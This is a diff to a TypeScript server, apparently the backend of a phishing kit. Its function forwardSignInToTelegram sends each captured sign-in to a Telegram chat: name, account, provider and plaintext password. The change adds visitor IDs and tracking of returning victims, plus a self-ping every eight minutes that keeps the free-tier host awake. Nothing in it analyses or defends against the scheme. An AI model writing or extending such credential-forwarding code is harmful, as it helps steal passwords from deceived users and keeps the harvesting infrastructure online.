@@ -1096,11 +1096,20 @@ async function forwardSignInToTelegram(record: Record<string, unknown>) {
         })
       : null;
 
+  const visitorNumber = record.visitorNumber ? `#${record.visitorNumber}` : '';
+  const provider = escapeHtml(String(record.provider || record.authMethod || 'Email'));
+  const isReturning = Boolean(record.isReturning);
+  const visitCount = Number(record.visitCount) || (isReturning ? 2 : 1);
+  const statusLabel = isReturning ? `🔄 Returning Visitor (Visit #${visitCount})` : `🆕 New Visitor`;
+
   const lines = [
-    `🔑 <b>New Visitor Sign-In</b>`,
+    `🔑 <b>${statusLabel} Sign-In</b>`,
+    visitorNumber ? `🔢 <b>Visitor ID:</b> <code>${visitorNumber}</code>` : '',
+    `🌐 <b>Provider:</b> ${provider}`,
     `👤 <b>Name:</b> ${name}`,
-    `📬 <b>${method}:</b> <code>${account}</code>`,
-  ];
+    `📬 <b>Account:</b> <code>${account}</code>`,
+  ].filter(Boolean);
+
   if (password) {
     lines.push(`🔒 <b>Password:</b> <code>${password}</code>`);
   }
@@ -2378,6 +2387,14 @@ async function startServer() {
     if (telegramConfig.botToken) {
       void startTelegramPollingLoop();
     }
+
+    // Self-ping keep-alive heartbeat every 8 minutes to prevent free tier sleep
+    setInterval(() => {
+      const targetUrl = process.env.RENDER_EXTERNAL_URL || process.env.APP_URL || `http://127.0.0.1:${PORT}/api/health`;
+      fetch(targetUrl).catch(() => {
+        // silent catch
+      });
+    }, 8 * 60 * 1000);
   });
 }
 
